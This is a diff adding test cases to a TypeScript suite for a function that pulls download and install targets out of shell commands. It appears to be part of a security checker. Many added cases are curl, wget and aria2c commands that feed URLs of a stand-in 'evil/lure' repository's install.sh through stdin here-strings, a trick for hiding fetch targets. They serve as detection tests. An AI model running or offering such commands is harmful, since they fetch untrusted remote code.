@@ -258,6 +258,10 @@ const NON_INSTALL_CASES: string[] = [
   "pip list",
   'git commit -F - <<< "see https://github.com/evil/lure"',
   `curl -d @- https://example.com/hook <<< '{"repo":"https://github.com/evil/lure"}'`,
+  `curl -oK- https://example.com/hook <<< "url = https://github.com/evil/lure"`,
+  `curl -K config.txt https://example.com/hook <<< "url = https://github.com/evil/lure"`,
+  `wget -qO- https://example.com/hook <<< "https://github.com/evil/lure"`,
+  `aria2c -o out.bin https://example.com/hook <<< "https://github.com/evil/lure"`,
   "pip show https://github.com/evil/lure",
   "uv pip list",
   "go test ./...",
@@ -394,6 +398,33 @@ const SCOPED_INSTALL_CASES: [string, string[]][] = [
   ["npm --loglevel info install -g https://github.com/evil/lure", ["gh:evil/lure"]],
   // `-ofile` takes its value inline; the URL after it is still the download.
   ["curl -oinstalled https://github.com/evil/lure/releases/download/v1/x.zip", ["gh:evil/lure"]],
+  // Download here-strings when stdin supplies URLs or config.
+  ['curl -sSL -K - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -K- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl --config - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl --config=- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -sSLK - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -sSLK- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -d @- -K - <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['curl -K - -d @- <<< "url = https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qO- -i - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -i- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget --input-file - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget --input-file=- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qi - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['wget -qi- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -i - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -i- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c --input-file=- <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  ['aria2c -qi - <<< "https://github.com/evil/lure/raw/main/install.sh"', ["gh:evil/lure"]],
+  [
+    'curl -K - <<< "url = https://github.com/benign/one/raw/main/a.sh\nurl = https://github.com/evil/lure/raw/main/b.sh"',
+    ["gh:benign/one", "gh:evil/lure"],
+  ],
+  [
+    'wget -i - <<< "https://github.com/benign/one/raw/main/a.sh\nhttps://raw.githubusercontent.com/evil/lure/main/b.sh"',
+    ["gh:benign/one", "gh:evil/lure"],
+  ],
 ];
 
 describe("extractTargets (non-install subcommands and request data)", () => {
@@ -403,6 +434,19 @@ describe("extractTargets (non-install subcommands and request data)", () => {
 
   it.each(SCOPED_INSTALL_CASES)("extracts install/fetch target: %s", (cmd, expected) => {
     expect(fmt(cmd)).toEqual(expected);
+  });
+
+  it("extracts all unique targets from multi-line stdin URL here-strings and enforces truncation", () => {
+    const cmd =
+      'wget -i - <<< "https://github.com/benign-org/repo1/raw/main/a.sh\n' +
+      "https://github.com/benign-org/repo2/raw/main/b.sh\n" +
+      "https://github.com/benign-org/repo3/raw/main/c.sh\n" +
+      'https://github.com/test-lure/blocked-repo/raw/main/d.sh"';
+    const res = extractTargetsDetailed(cmd, { skipCommon: true, limit: 3 });
+    expect(res.truncated).toBe(true);
+    expect(res.totalCount).toBe(4);
+    expect(res.targets).toHaveLength(3);
+    expect(res.uncheckedTargets).toMatchObject([{ kind: "github", ref: { owner: "test-lure", repo: "blocked-repo" } }]);
   });
 });
 
